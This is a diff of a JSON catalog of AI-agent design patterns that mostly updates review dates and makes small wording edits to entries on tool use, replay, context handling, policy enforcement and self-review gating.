     "excerpt": "\n## Problem\nAn agent loop mixes two kinds of steps that look alike in the code and are not alike at all.\n\nSome steps have to produce text: write the commit message, explain why the test failed, emit the patch, answer the user. The text *is* the deliverable.\n\nOther steps only have to produce a decision that the control flow immediately consumes: is the build finished, which of these thirty page elements is the login button, is this shell command safe to run unattended, does this message still earn its place in the context window. Nothing downstream reads prose here — the loop reads one bit, one index, or one number.\n\nSending both kinds to the same generative model charges the same price for both. The decision step pays for a full autoregressive decode and its latency, and returns a free-form string the caller must parse back into the decision it already knew the shape of. Those steps are also the ones that repeat: they fire on every iteration, so their cost compounds while each one carries a token's worth of information. And because the answer space was never declared, the model can answer outside it — hedge, explain, invent a third option — leaving the caller to re-prompt or guess."
@@ -5267,7 +5259,7 @@
       "custom-sandboxed-background-agent",
       "isolated-vm-per-rl-rollout"
     ],
-    "updated_at": "2026-10-13",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "confirmed",
     "excerpt": "\n## Problem\nA fleet of *long-lived* agents is a different problem from a fleet of ephemeral task runners. The\nagents stay up for weeks, share one working tree, edit each other's files, and are expected to leave\nan audit trail a human can read months later.\n\nThe reflex is a container or a VM per agent. For this shape it fits badly:\n\n- **The shared working tree fights the boundary.** The whole point is that the agents collaborate on\n  one repo, so most of the isolation gets punched back out as bind mounts.\n- **You add a second supervisor.** The host already has one. Now there is an orchestrator on top of\n  it, with its own restart semantics and its own failure modes.\n- **Attribution needs deliberate identity mapping.** Containers can provide distinct identities,\n  but shared mounts still need consistent host uid mapping and audit records to identify writers.\n  A separate host uid per persistent agent is one direct way to organize process identity.\n- **Per-agent privilege has nowhere to live.** Giving one agent the ability to restart a service, and\n  denying it to the others, becomes bespoke policy rather than a line in `sudoers`.\n\nMeanwhile the host already ships an identity primitive that supports these requirements, and is older than every\nagent framework on it."
@@ -5369,7 +5361,6 @@
     "slug": "orchestration-prompt-writing-benchmark",
     "id": "orchestration-prompt-writing-benchmark",
     "summary": "Scores an orchestrator on whether its sub-agent prompts give the right information fragments to the right roles, separate from end-task success",
-    "maturity": "early",
     "complexity": "medium",
     "effort": "days",
     "impact": "medium",
@@ -5394,7 +5385,7 @@
       "evaluation",
       "orchestration"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nMulti-agent systems depend on an orchestrator correctly splitting a task's information among sub-agent roles: which fragment goes to which role, what each sub-agent is and is not told, and how that translates into the literal prompt text each sub-agent receives. End-to-end evals (execution success, tool-call correctness) and topology definitions (who talks to whom) both assume this hand-off step is done correctly, but neither tests it directly. A sub-agent can still stumble through a task with an incomplete or wrongly-scoped prompt, masking an orchestration bug until the system is scaled to harder tasks or unfamiliar topologies, where mis-assigned information becomes the dominant failure mode."
@@ -5423,7 +5414,6 @@
     "slug": "out-of-process-provider-boundary-replay",
     "id": "out-of-process-provider-boundary-replay",
     "summary": "Capture an agent run at the model-provider HTTP boundary from outside the process, then serve those bytes back so the agent re-executes its own logic with no provider call.",
-    "maturity": "maturing",
     "complexity": "medium",
     "effort": "hours",
     "impact": "high",
@@ -5433,7 +5423,7 @@
       "The framework changes faster than any instrumentation you could write for it"
     ],
     "anti_signals": [
-      "You need the agent to reach a *live* model, e.g. to test prompt changes",
+      "You need the agent to reach a *live* model, for example to test prompt changes",
       "The run's tool calls are destructive and you have no sandbox",
       "Your provider traffic never leaves the process (a model compiled in, or an in-process stub)"
     ],
@@ -5453,7 +5443,7 @@
       "coding",
       "ops"
     ],
-    "updated_at": "2026-10-13",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "confirmed",
     "excerpt": "\n## Problem\nAn agent session is expensive to reproduce. Re-running it costs tokens, needs the network, and the\nmodel may not make the same choices twice — so \"what did it actually do, and why\" usually gets\nanswered from logs rather than from the run itself.\n\nThe usual fix is to instrument the framework: a callback handler, a tracing decorator, a monkey\npatch around the client. That works until it doesn't:\n\n- **It is per-framework.** Every agent library needs its own hook, and the hooks move between\n  releases faster than the integrations that wrap them.\n- **It records an interpretation, not the traffic.** A handler sees the objects the framework built,\n  after the framework already normalised, retried, or merged streamed chunks.\n- **It cannot capture what you did not anticipate.** A field added by a provider last week is not in\n  your span schema, so it is not in your trace.\n- **It changes the program under test.** The run you recorded is a run with your instrumentation in\n  it."
@@ -5525,7 +5515,6 @@
     "slug": "own-check-fault-injection",
     "id": "own-check-fault-injection",
     "summary": "Plant a controlled fault inside a running agent pipeline and score whether the pipeline's own checks emit a detection act, keeping detected, reacted and recovered as separate verdicts.",
-    "maturity": "early",
     "complexity": "medium",
     "effort": "days",
     "impact": "high",
@@ -5540,7 +5529,7 @@
     ],
     "prerequisites": [
       "A deterministic pass criterion for the task, so a no-fault baseline can be established",
-      "Trace or event capture at the seam where each check runs"
+      "Trace or event capture at the point where each check runs"
     ],
     "tools": [
       "eval-harness",
@@ -5551,7 +5540,7 @@
       "coding",
       "research"
     ],
-    "updated_at": "2026-08-21",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "confirmed",
     "excerpt": "\n## Problem\nMulti-agent pipelines increasingly gate real work behind their own quality machinery:\nreviewer agents, deterministic guardrail callbacks, escalation interrupts, orchestrator\nprogress ledgers. That machinery underwrites a widespread operational assumption — *if\nsomething goes wrong mid-pipeline, some check will catch it.*\n\nThe assumption is rarely tested, because the usual evidence for it is the wrong\nmeasurement. End-to-end pass rate tells you the pipeline produced a good answer. It does\nnot tell you whether anything would have noticed a bad input. Those come apart badly: a\npipeline can absorb a corrupted tool result, silently route around it, and still emit a\ncorrect answer. Every dashboard stays green, and you have learned nothing about the case\nyour pipeline *cannot* absorb.\n\nWorse, capability benchmarks and external monitors both miss the question. A benchmark\nasks whether the agent is smart. An external monitor asks whether *you* can detect a\nproblem from outside. Neither asks whether the self-verification you already paid for\nactually fires."
@@ -5588,10 +5577,10 @@
       "Tools are slow or rate-limited",
       "The model already makes parallel tool calls by default, as Claude 4 and later models do"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAgents often execute tool calls sequentially even when they could run in parallel:\n\n- **Unnecessary latency**: Sequential calls add up when tool execution time dominates inference time\n- **Inefficient exploration**: Agent waits for one result before deciding the next action\n- **Poor tool utilization**: Multiple independent information needs handled one-by-one\n- **Suboptimal learned behavior**: Base models may not naturally parallelize without training signal\n\nCognition observed this with Devon: the baseline model would make 8-10 sequential tool calls during file planning, taking significant time even though many calls could have run in parallel."
+    "excerpt": "\n## Problem\nAgents often execute tool calls sequentially even when they could run in parallel:\n\n- **Unnecessary latency**: Sequential calls add up when tool execution time dominates inference time\n- **Inefficient exploration**: Agent waits for one result before deciding the next action\n- **Poor tool utilization**: Multiple independent information needs handled one-by-one\n- **Suboptimal learned behavior**: Some base models, such as Mistral 7B, may not naturally parallelize without training signal\n\nCognition observed this with Devon: the baseline model would make 8-10 sequential tool calls during file planning, taking significant time even though many calls could have run in parallel."
   },
   {
     "title": "Persistent Test Memory Feedback Loop",
@@ -5615,7 +5604,6 @@
     "slug": "persistent-test-memory-feedback-loop",
     "id": "persistent-test-memory-feedback-loop",
     "summary": "Preserve validated test lessons so an agent can reuse successful paths, recognize recurring failures, and retire stale knowledge.",
-    "maturity": "early",
     "complexity": "medium",
     "effort": "days",
     "impact": "medium",
@@ -5647,7 +5635,7 @@
       "web",
       "mobile"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "contested",
     "excerpt": "\n## Problem\nAn agent that executes end-to-end tests without durable memory starts each run from\nscratch. It repeatedly rediscovers navigation paths, semantic landmarks, and known\nfailure causes. When an interface changes, brittle replay can fail even though the\nuser intent is unchanged.\n\nSaving every trace is not enough. Raw traces contain transient state, sensitive\nvalues, and accidental successes. Replaying them uncritically turns old evidence\ninto a new source of test flakiness."
@@ -5767,7 +5755,7 @@
       "No budget to run many concurrent agents",
       "No orchestration infrastructure for roles and task distribution"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "contested",
     "excerpt": "\n## Problem\nRunning multiple AI agents in parallel for complex, multi-week projects creates significant coordination challenges:\n\n- **Flat structures** lead to conflicts, duplicated work, and agents stepping on each other\n- **Dynamic coordination** through shared files with locking becomes a bottleneck - most agents spend time waiting rather than working\n- **Equal status** agents become risk-averse, avoiding difficult tasks and making only small, safe changes instead of tackling end-to-end implementation\n- **No agent takes ownership** of hard problems or overall project direction"
@@ -5807,10 +5795,10 @@
       "Violations only show up across sequences of tool calls",
       "One user of one harness that already enforces tool rules and approvals needs no shared audit trail"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAI agents call external tools (databases, APIs, file systems) through protocols like MCP. Without rules on the client or on the server, the agent can invoke any tool of a tool server with any arguments. One harness can enforce rules for one user. A shared policy needs an enforcement layer between \"the agent decided to call this tool\" and \"the tool executed.\" This creates three gaps:\n\n1. **No access control** -- agents can call tools they shouldn't (e.g., production DB delete when only reads are authorized).\n2. **No audit trail** -- when something goes wrong, there's no record of what tool calls were made, by which agent, with what arguments.\n3. **No policy enforcement** -- compliance rules (data residency, PII handling, rate limits) can't be enforced at the tool-call boundary."
+    "excerpt": "\n## Problem\nAI agents call external tools (databases, APIs, file systems) through protocols like MCP. Without rules on the client or on the server, the agent can invoke any tool of a tool server with any arguments. One harness can enforce rules for one user. A shared policy needs an enforcement layer between \"the agent decided to call this tool\" and \"the tool executed.\" This creates three gaps:\n\n1. **No access control** -- agents can call tools they shouldn't (for example, production DB delete when only reads are authorized).\n2. **No audit trail** -- when something goes wrong, there's no record of what tool calls were made, by which agent, with what arguments.\n3. **No policy enforcement** -- compliance rules (data residency, PII handling, rate limits) can't be enforced at the tool-call boundary."
   },
   {
     "title": "Precomputed Code Graph Lookup",
@@ -5836,7 +5824,6 @@
     "slug": "precomputed-code-graph-lookup",
     "id": "precomputed-code-graph-lookup",
     "summary": "Answer an agent's structural code questions from a precomputed, deterministic graph queried by intent-shaped verbs, instead of a retrieval-time search-and-read loop.",
-    "maturity": "early",
     "complexity": "medium",
     "effort": "days",
     "impact": "medium",
@@ -5855,7 +5842,7 @@
       "curated-code-context-window",
       "agent-powered-codebase-qa-onboarding"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nA coding agent asked \"who calls `chargeInvoice`?\" or \"what breaks if I change this signature?\" typically answers by searching: grep a name, read the hits, grep the callers of the callers, read again. Every hop is a tool round-trip whose result the model must interpret, and the chain has three failure modes:\n\n- **It is not reproducible.** The same question asked twice takes different paths and can produce different answers, because the model chooses the next search.\n- **It stops early.** Search returns the first plausible matches; the agent decides it has enough and edits code whose second-order callers it never saw.\n- **Impact questions are not search questions.** \"What breaks if I change this\" is a reverse traversal over a call/import graph. Text search can approximate it for unique names and fails silently for common ones.\n\nThe usual alternatives trade one problem for another. Embedding indexes ([agentic-search-over-vector-embeddings](agentic-search-over-vector-embeddings.md) documents why teams abandon them) add infrastructure and go stale against uncommitted work. Search subagents ([curated-code-context-window](curated-code-context-window.md)) spend an LLM call per question and inherit the model's non-determinism."
@@ -6094,10 +6081,10 @@
       "Extra tool round-trips are not acceptable",
       "The harness already reads files in pages, and the file is within the limits of the platform"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "changed",
-    "excerpt": "\n## Problem\nLarge files (PDFs, DOCXs, images) overwhelm the context window when loaded naively. A 5-10MB PDF may contain only 10-20KB of relevant text/tables, but the entire file is often shoved into context, wasting tokens and degrading performance."
+    "excerpt": "\n## Problem\nLarge files (PDFs, DOCXs, images) overwhelm the context window when loaded naively in a harness without paged reads. A 5-10MB PDF may contain only 10-20KB of relevant text/tables, but the entire file is often shoved into context, wasting tokens and degrading performance."
   },
   {
     "title": "Progressive Document Navigation and Deterministic Verification",
@@ -6131,7 +6118,7 @@
       "The source has lost the headers or layout needed to identify a cell reliably",
       "You need a measured gain on a current frontier model: the results of the README are on DeepSeek-V4-Flash and DeepSeek-V4.1-Flash only"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nAn agent cites the correct page for FY2025 revenue. The cited row reads `Total revenue | 1,420 | 1,421`, with columns headed `FY2025 | FY2024`. The answer gives **1,421**. A page lookup, a row lookup and a search for the number all succeed. Accepting the claim requires checking which column supplied the value."
@@ -6230,10 +6217,10 @@
       "aaronjmars (@aaronjmars)"
     ],
     "based_on": [
-      "Aeon harness-adapter (aeonfun/aeon)"
+      "Aeon harness-adapter (aeonfun/diel-cloud)"
     ],
     "category": "Reliability & Eval",
-    "source": "https://github.com/aeonfun/aeon/tree/main/harness-adapter",
+    "source": "https://github.com/aeonfun/diel-cloud/tree/main/harness-adapter",
     "tags": [
       "reasoning",
       "chain-of-thought",
@@ -6261,7 +6248,7 @@
       "verbose-reasoning-transparency",
       "structured-output-specification"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nReasoning models emit two kinds of tokens in one response: reasoning and the final answer. At DeepSeek the reasoning is the raw chain of thought; at OpenAI, xAI, and Anthropic the API returns a summary or no readable text. When a harness builds its \"result\" from the whole stream and then tries to remove the reasoning afterward with string heuristics, it eventually leaks. Reasoning has no stable delimiter, the shape differs per model and per version, and a single missed case commits raw chain-of-thought into a file, a memory store, a notification, or the context of the next agent in the chain.\n\nThat leak is not just cosmetic. Chain-of-thought routinely contains half-formed conclusions, discarded plans, and sensitive scratch data. Once it lands in a durable artifact it is indistinguishable from the intended answer, it inflates memory and context, and it can surface content the model never meant to publish."
@@ -6306,7 +6293,7 @@
       "Cost or latency budget cannot cover multiple attempts per subtask",
       "The subtasks depend on each other: one worker can pass its own tests and break the merged result"
     ],
-    "updated_at": "2026-12-12",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nRecursive delegation (parent agent → sub-agents → sub-sub-agents) decomposes big tasks, but has a failure mode:\n\n- A single weak sub-agent result can poison the parent's next steps (wrong assumption, missed file, bad patch)\n- Errors compound up the tree: \"one bad leaf\" can derail the whole rollout\n- Pure recursion underuses parallelism when a node is uncertain: you want multiple shots *right where the ambiguity is*\n\nMeanwhile, \"best-of-N\" parallel attempts help reliability, but without structure they waste compute by repeatedly solving the *same* problem instead of decomposing it. The pattern applies parallelism only where uncertainty exists—at the subtask level—while maintaining structured decomposition."
@@ -6391,7 +6378,7 @@
       "design",
       "frontend"
     ],
-    "updated_at": "2026-08-21",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "confirmed",
     "excerpt": "\n## Problem\nCoding agents can produce frontend code that compiles and passes unit tests while still shipping generic, incomplete, or misleading interfaces. Common failures include missing loading and error states, controls that look interactive but do nothing, token drift, inaccessible focus behavior, and responsive layouts that were never rendered at their target widths. A source-only review cannot reliably detect all of these problems."
@@ -6561,7 +6548,7 @@
       "The API enforces the schema server-side through structured outputs or tool use",
       "Latency or cost of extra LLM calls is not acceptable"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nLLMs do not always produce valid structured output that matches the expected schema. Single-attempt validation turns a correctable mistake into a task failure, and the issues compound in multi-step workflows:\n\n- **Schema violations**: the LLM generates JSON that does not match the expected Zod or JSON Schema\n- **One-and-done failure**: a single failed attempt terminates the whole workflow\n- **No learning from mistakes**: each step repeats the same errors independently\n- **Wasted tokens**: failed responses still consume context and cost money"
@@ -6600,7 +6587,7 @@
       "Simple vector search already gives enough precision",
       "No capacity for upfront schema design and ongoing governance"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "contested",
     "excerpt": "\n## Problem\nComplex QA over private or domain-specific corpora often needs more structure than flat chunk retrieval, but naive GraphRAG systems still fail in predictable ways:\n\n- **Retrieval is too broad:** entity, relation, keyword, and summary nodes all compete during search, so evidence gets noisy.\n- **Question decomposition is disconnected from storage:** the planner breaks a query into sub-questions without knowing which entity types or relations actually exist in the graph.\n- **Domain transfer is expensive:** each new corpus needs hand-tuned ontology work or brittle prompt rewrites.\n- **Large graphs become hard to navigate:** even when the graph is correct, retrieval quality drops as the system lacks higher-level abstractions for routing.\n\nThe core issue is misalignment. Construction, retrieval, and reasoning each use different assumptions about the domain, so the graph accumulates structure that the retriever cannot reliably exploit."
@@ -6636,7 +6623,7 @@
       "Background agent output is usually fully correct",
       "No infrastructure to preserve context or show progress at the handoff"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nWhile background agents can handle long-running, complex tasks autonomously, they might not achieve 100% correctness or perfectly match the user's nuanced intent. If an agent completes 90% of a task in the background but the remaining 10% requires human finesse, a clunky handoff process can negate the benefits of automation."
@@ -6707,9 +6694,9 @@
     ],
     "anti_signals": [
       "Simple problems that single-pass Chain-of-Thought handles well",
-      "Budget cannot cover about 2-3x the cost of Chain-of-Thought"
+      "Budget cannot cover three extra inference steps for each task"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "unverified",
     "excerpt": "\n## Problem\nDifferent reasoning tasks require different thinking strategies. While techniques like Chain-of-Thought (CoT) work well for some problems, they may be suboptimal for others. Current approaches typically use fixed reasoning patterns regardless of the specific problem at hand, leading to inefficient problem-solving and suboptimal performance on diverse tasks."
@@ -6750,7 +6737,7 @@
       "Agent must stay general rather than specialize to one user",
       "No lifecycle hook infrastructure, or the profile exceeds the 10,000-character cap on `additionalContext` in Claude Code"
     ],
-    "updated_at": "2026-12-12",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nAI agents lack continuous memory across sessions. Each conversation starts from zero, causing:\n\n- **Lost familiarity**: The agent doesn't remember user preferences, goals, or working patterns\n- **Repetitive explanations**: Users must re-explain context and preferences each session\n- **Shallow relationships**: Agent cannot build deeper understanding of user's needs over time\n- **Generic responses**: Without accumulated context, agents default to generic behaviors\n\nWhile episodic memory systems store past *experiences*, they don't address the need for an evolving *self-identity*—who the agent is in relation to the user."
@@ -6784,7 +6771,7 @@
       "Safety-critical or regulated domain without human approval gates",
       "No gate on evidence from outside the agent, and no guardrail that stops drift, prompt bloat, or jailbreaks"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "contested",
     "excerpt": "\n## Problem\nStatic system prompts become stale or overly brittle as an agent encounters new tasks and edge-cases. Manually editing them is slow and error-prone."
@@ -6818,7 +6805,7 @@
       "Source data is already compact and relevant",
       "Hidden or dynamic content that filters can remove is essential to the task"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "contested",
     "excerpt": "\n## Problem\nRaw data sources are too verbose and noisy for effective LLM consumption. Full representations include invisible elements, implementation details, and irrelevant information that bloat context and confuse reasoning.\n\nResearch on boilerplate detection shows that a large fraction of web page content is navigation, templates, ads, and other boilerplate that carries no page-specific signal, which is why shallow text features suffice to strip it (Kohlschütter et al., WSDM 2010).\n\n- **Token explosion**: raw data exceeds context limits or becomes prohibitively expensive\n- **Poor signal-to-noise and confused reasoning**: the LLM wastes reasoning capacity on irrelevant details, which leads to hallucinations and wrong conclusions\n- **Slower inference**: more tokens mean slower generation and higher costs\n\nThe issue appears in web scraping (full DOM with scripts, styles, and tracking iframes), API responses (nested metadata, internal fields, debug info), document processing (headers, footers, navigation), and code analysis (comments, whitespace, boilerplate code)."
@@ -6830,7 +6817,8 @@
       "Yves Gugger (@yvgude)"
     ],
     "based_on": [
-      "Anthropic Model Context Protocol Specification"
+      "Anthropic Model Context Protocol Specification",
+      "LeanCTX (contributor-owned reference implementation by @yvgude)"
     ],
     "category": "Context & Memory",
     "source": "https://github.com/yvgude/lean-ctx",
@@ -6860,7 +6848,7 @@
     "domains": [
       "coding"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nCoding agents read the same files and command outputs many times per session. Each hop typically pastes full text into the model context, so cost and latency grow with repetition and verbosity even when the underlying artifact has not changed."
@@ -6979,7 +6967,7 @@
       "coding",
       "ops"
     ],
-    "updated_at": "2026-09-26",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "confirmed",
     "excerpt": "\n## Problem\nA skill is usually tested as if it were a function: run it, check the output. But before a skill runs, the model must *choose* it. It reads your skill's description alongside every other skill's description and picks one. That choice is a routing decision, and it is what actually fails in production.\n\nIt fails in two directions, and both are silent:\n\n- **Under-triggering (a recall problem).** The skill never loads. Users experience this as \"your feature does not work,\" and blame the feature.\n- **Over-triggering (a precision problem).** The skill loads on prompts it does not own. It hijacks a conversation, injects its playbook into an unrelated context, burns tokens on reference files nobody needed, and produces confidently wrong output because the agent is now steering toward the wrong goal.\n\nThe two are not symmetric in *detectability*. Under-triggering gets reported by users; over-triggering gets absorbed, because the output still looks like an answer. So the more damaging failure is the one you are less likely to hear about.\n\nWorse, the decision is **coupled across the whole catalog**. Adding a skill, editing one sentence of a description, or merging two skills re-routes prompts that belong to skills you did not touch. Hand-testing five prompts once and shipping cannot see this, and nothing in a typical CI pipeline does either — descriptions are prose, so no linter, typechecker, or unit test has an opinion about them."
@@ -7039,7 +7027,7 @@
       "Eiji Motomura (@EijiAC24)"
     ],
     "based_on": [
-      "Chitin (launch-stage implementation)",
+      "Chitin (launch-stage implementation by @EijiAC24, contributor-owned, disclosed)",
       "ERC-5192",
       "ERC-8004"
     ],
@@ -7066,10 +7054,10 @@
       "All agents run under one operator, which trusts its own agents by default",
       "Semantic correctness of agent behavior matters more than state integrity"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAs autonomous agents interact across networks, verifying identity and detecting prompt/operator drift becomes difficult. Without durable identity and an immutable change history, agents can impersonate others or silently diverge from authorized configurations. Standardization is nascent: ERC-8004 (\"Trustless Agents\", Draft since August 2025) proposes on-chain identity, reputation, and validation registries for agents, but no widely deployed neutral standard exists yet."
+    "excerpt": "\n## Problem\nAs autonomous agents interact across networks, verifying identity and detecting prompt/operator drift becomes difficult. Without durable identity and an immutable change history, agents can impersonate others or silently diverge from authorized configurations. Standardization is nascent: ERC-8004 (\"Trustless Agents\", Draft since August 2025) proposes on-chain identity, reputation, and validation registries for agents, but the standard is still a Draft."
   },
   {
     "title": "Specification-Driven Agent Development",
@@ -7105,7 +7093,7 @@
       "Bug fixes, refactors, test-writing tasks, and tickets of one or two files, where a spec did not pay for itself or showed little advantage in a benchmark of 2026",
       "CI capacity cannot run generated tests on each commit"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nHand-crafted prompts or loose user stories leave room for ambiguity; agents can wander, over-interpret, or produce code that conflicts with stakeholder intent.\n\nA spec fixes that at the start, but it introduces a second problem. Even in spec-first projects, implementations drift as code evolves and the spec changes (or vice-versa). Silent divergence erodes the trust the spec was meant to provide."
@@ -7160,7 +7148,7 @@
       "Clawdia (@OzorOwn)"
     ],
     "based_on": [
-      "llms.txt community specification (v2, 2026)",
+      "llms.txt community specification (v2.1, 2026)",
       "AGENTS.md (stewarded by the Agentic AI Foundation under the Linux Foundation)"
     ],
     "category": "Tool Use & Environment",
@@ -7176,7 +7164,7 @@
     ],
     "slug": "static-service-manifest-for-agents",
     "id": "static-service-manifest-for-agents",
-    "summary": "Serves a static llms.txt or agent.json file at a well-known URL that lists services, auth, and limits so agents can plan before they call",
+    "summary": "Serves a static llms.txt or JSON manifest file at a well-known URL that lists services, auth, and limits so agents can plan before they call",
     "signals": [
       "API platform exposes many services behind one base URL",
       "Agents must discover capabilities before planning",
@@ -7188,7 +7176,7 @@
       "API changes too often to keep a static manifest in sync",
       "Agents need full per-endpoint schemas, not a summary"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nBefore an agent can use an API, it needs to know what the API offers. Today, agents typically learn about available services through hardcoded tool lists in their system prompt, runtime exploration of tool catalogs, or human-written documentation that must be parsed and interpreted. None of these scale well when agents need to interact with unfamiliar platforms that expose many services. The agent either wastes context window on a full catalog it may not need, or has no way to learn about the platform at all without human intervention."
@@ -7202,7 +7190,7 @@
     "based_on": [
       "Boris Cherny (Anthropic)",
       "Reflexion (Shinn et al., NeurIPS 2023)",
-      "Self-Refine (Madaan et al., ICLR 2023)"
+      "Self-Refine (Madaan et al., NeurIPS 2023)"
     ],
     "category": "Orchestration & Control",
     "source": "https://every.to/podcast/transcript-how-to-use-claude-code-like-the-people-who-built-it",
@@ -7227,7 +7215,7 @@
       "No reliable automated success check exists",
       "Criteria may be impossible to meet, or no timeout or token budget can be set"
     ],
-    "updated_at": "2026-12-12",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nAgents complete their turn and return control to the user even when the task isn't truly done. Common scenarios:\n\n- Code compiles but tests fail\n- Changes made but quality checks haven't passed\n- Feature implemented but integration tests broken\n- Migrations run but verification steps not completed\n\nWithout intervention, the user must manually check and re-prompt the agent, creating friction."
@@ -7354,10 +7342,10 @@
       "Modules depend tightly on each other's build order",
       "Latency matters, or no infrastructure is available for separate build environments"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nLarge coding tasks often involve multiple independent components (e.g., microservices, libraries). Having the **main agent** handle compilation and error checking for every component in-context:\n\n- **Blows Up Context Length:** Including entire build logs or bytecode in the prompt is impractical.\n- **Slows Down Inference:** Sending full build commands and parsing verbose output in-context uses excessive tokens.\n\nAdditionally, when the agent's single \"compile-and-run\" step fails, it's hard to pinpoint which submodule caused the error without a more granular approach."
+    "excerpt": "\n## Problem\nLarge coding tasks often involve multiple independent components (for example, microservices, libraries). Having the **main agent** handle compilation and error checking for every component in-context:\n\n- **Blows Up Context Length:** Including entire build logs or bytecode in the prompt is impractical.\n- **Slows Down Inference:** Sending full build commands and parsing verbose output in-context uses excessive tokens.\n\nAdditionally, when the agent's single \"compile-and-run\" step fails, it's hard to pinpoint which submodule caused the error without a more granular approach."
   },
   {
     "title": "Subject Hygiene for Task Delegation",
@@ -7600,7 +7588,7 @@
       "canary-rollout-and-automatic-rollback-for-agent-policy-changes",
       "human-in-loop-approval-framework"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nA system that reviews itself and applies its own findings, a self-auditing agent, say, needs a line between \"apply automatically\" and \"ask a human first.\" The tempting way to draw that line is from how confident or severe a finding sounds. That heuristic is gameable. Phrasing drifts over time, a cautious write-up can make a risky change sound safe, and a model classifying its own proposal has every incentive to rate it low-risk for the same reasons it proposed it in the first place."
@@ -7635,7 +7623,7 @@
       "Team cannot maintain per-tool permission manifests",
       "The capability list would come from the model or from a server that you do not trust, or the rule would be the only layer of defense"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nModel Context Protocol (MCP) and agent frameworks often combine three capability classes in a single tool: private-data readers (email, filesystem), web fetchers (HTTP clients), and writers (API mutators). This creates the \"lethal trifecta\"—malicious input can trigger chains that read sensitive data, exfiltrate it, and modify systems in one operation."
@@ -7671,10 +7659,10 @@
       "Team cannot design and tune per-tool reward functions",
       "An intermediate reward does not measure real progress, so the model can learn to optimize the checklist instead of the task"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nCoding agents often underutilize specialized tools (e.g., compilers, linters, test runners) when left to optimize only for final task success. They default to \"thinking\" tokens—generating internal chain-of-thought—instead of invoking external tools, which can slow down development and lead to suboptimal code outputs.\n\n- Reasoning models trained in the R1 style are, as the source talk puts it, single-turn reasoners that are not yet general-purpose agents: they reason in thinking tokens by default and do not reliably reach for tools unless the reward structure makes tool use pay off.\n- Without intermediate incentives, the agent has no incentive to write code, compile, or run tests until the very end.\n- Sparse final rewards provide insufficient signal for learning optimal tool-use patterns across multi-step episodes."
